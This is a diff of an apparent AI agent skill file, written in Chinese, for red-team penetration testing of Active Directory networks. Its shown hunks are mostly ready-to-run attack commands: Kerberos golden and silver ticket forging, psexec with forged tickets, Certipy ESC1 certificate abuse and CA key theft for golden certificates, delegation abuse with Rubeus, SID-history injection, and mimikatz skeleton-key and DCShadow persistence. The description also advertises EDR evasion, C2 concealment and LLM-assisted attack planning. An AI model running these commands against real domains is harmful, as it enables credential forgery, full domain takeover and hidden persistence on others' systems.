@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/network-penetration-testing/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/network-penetration-testing/SKILL.md on 2026-10-21 -->
+
 ---
 name: network-penetration-testing
 description: 网络渗透测试/红队攻击链深度专业技能（资深攻防专家版 v3.0）：红队攻击链整体规划与MITRE ATT&CK TTP映射、目标建模与决策树、高级外网打点(钓鱼联动/供应链/云资产入口)、隧道代理与C2隐蔽、内网信息收集与BloodHound CE图分析、AD域渗透深化(Kerberoast/DCSync/ADCS ESC1-16/委派滥用/信任关系/混合身份Azure AD)、EDR环境高级横向(LOTL/无文件/内存执行)、权限提升、域控接管与持久化、攻击模拟自动化(Caldera/Atomic Red Team/Sliver)、AI大模型辅助红队作战(路径规划/自动化编排/报告生成)、红队报告与复盘方法论，从信息收集到全域接管完整攻击链
 version: 3.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/network-penetration-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/network-penetration-testing/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/network-penetration-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/network-penetration-testing/…')`，不要相对 `references/legacy/` 解析。
 
@@ -348,7 +353,7 @@ hashcat -m 13100 spn.hashes wordlist.txt
 # 黄金票据（需要 krbtgt Hash，T1558.001）
 impacket-ticketer -nthash KRBTGT_HASH -domain-sid S-1-5-21-xxx -domain corp.local Administrator
 export KRB5CCNAME=Administrator.ccache
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/Administrator@dc.corp.local
 
 # 白银票据（需要目标服务 Hash，T1558.002）
 impacket-ticketer -nthash SERVICE_HASH -domain-sid S-1-5-21-xxx -domain corp.local -spn cifs/dc.corp.local user
@@ -422,7 +427,7 @@ ADCS 是 2024-2026 年**最高产的域提权面**：83% 的 AD 渗透在数小�
 
 ```bash
 # Certipy 5.1.0（支持 ESC1-ESC16 全谱检测与利用）
-certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
+certipy find -u user@corp.local -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 # 常见漏洞模板：
 # ESC1: 客户端认证 + 请求者可指定 SAN
 # ESC2: Any Purpose 模板（可伪造任意用途证书）
@@ -437,8 +442,8 @@ certipy find -u <EMAIL-REDACTED> -p pass -dc-ip 10.0.0.1 -vulnerable -stdout
 # ESC16: 新的证书映射绕过面
 
 # ESC1 利用（以域管身份申请证书）
-certipy req -u <EMAIL-REDACTED> -p pass -target 10.0.0.1 -ca 'CORP-CA' \
-  -template 'VulnTemplate' -upn '<EMAIL-REDACTED>' -out admin.pfx
+certipy req -u user@corp.local -p pass -target 10.0.0.1 -ca 'CORP-CA' \
+  -template 'VulnTemplate' -upn 'administrator@corp.local' -out admin.pfx
 # 用证书做 PKINIT 认证（无需域管密码）
 certipy auth -pfx admin.pfx -dc-ip 10.0.0.1 -domain corp.local
 # 输出 NTLM hash 后 PTH → DCSync
@@ -477,7 +482,7 @@ impacket-addcomputer corp.local/user:pass -computer-name 'evil$' \
 impacket-rbcd -delegate-to 'dc.corp.local' -delegate-from 'evil$' \
   corp.local/user:pass -action write -dc-ip 10.0.0.1
 Rubeus.exe s4u /user:evil$ /rc4:HASH /impersonateuser:administrator /msdsspn:host/dc.corp.local /ptt
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/administrator@dc.corp.local
 ```
 
 ### 6.3 信任关系攻击
@@ -487,7 +492,7 @@ impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
 nltest /domain_trusts /all_trusts
 impacket-getTGT corp.local/user:pass -dc-ip 10.0.0.1
 # 跨域/跨林横向（用当前域 TGT 访问对方域资源）
-impacket-psexec -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-psexec -k -no-pass corp.local/user@dc.child.corp.local
 # SID History 注入（跨域提权，需域管权限）
 mimikatz # kerberos::golden /user:evil /domain:corp.local /sid:S-1-5-21-xxx \
            /sids:S-1-5-21-yyy-512 /krbtgt:HASH /ptt   # 注入对方域 Domain Admins SID
@@ -693,7 +698,7 @@ mimikatz # misc::skeleton
 mimikatz # lsadump::dcshadow /object:user /attribute:userPassword /value:NewPass
 # 黄金证书（Certipy）
 certipy ca -ca 'CORP-CA' -backup -u administrator -p pass -dc-ip 10.0.0.1   # 导出 CA 私钥
-certipy forge -ca-pfx ca.pfx -upn <EMAIL-REDACTED> -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
+certipy forge -ca-pfx ca.pfx -upn administrator@corp.local -subject 'CN=Administrator,CN=Users,DC=corp,DC=local'
 ```
 
 ## 十、攻击模拟与自动化
@@ -981,3 +986,27 @@ Watson/Windows-Exploit-Suggester # 补丁差集提权建议
 
 - 手法：`docs/playbooks/内网扫描与横向.md`
 - 工具：`python3 tools/tunnel-kit/internal_scan.py --help`
+
+## 壳层新增（2026-11-21 同步）
+
+> 完整原文（含完整 CVE 表 / 变体矩阵 / 命令全集）：`skill_view(name='network-penetration-testing', file_path='references/full.md')`
+<!-- split-index -->
+## Section index
+- [概述](references/split-01-section.md)
+- [一、红队攻击链整体规划与 TTP 映射](references/split-02-ttp.md)
+- [二、高级外网打点](references/split-03-section.md)
+- [三、隧道与代理](references/split-04-section.md)
+- [四、内网信息收集](references/split-05-section.md)
+- [五、AD 域渗透基础攻击](references/split-06-ad.md)
+- [六、AD 高级攻击深化](references/split-07-ad.md)
+- [七、EDR 环境下的高级横向移动](references/split-08-edr.md)
+- [八、权限提升](references/split-09-section.md)
+- [九、域控接管与持久化](references/split-10-section.md)
+- [十、攻击模拟与自动化](references/split-11-section.md)
+- [十一、AI 大模型结合红队作战](references/split-12-ai.md)
+- [十二、红队报告与复盘方法论](references/split-13-section.md)
+- [十三、工具链](references/split-14-section.md)
+- [十四、测试检查清单](references/split-15-section.md)
+- [十五、修复与防御建议](references/split-16-section.md)
+- [十六、注意事项与合规声明](references/split-17-section.md)
+- [真源](references/split-18-section.md)
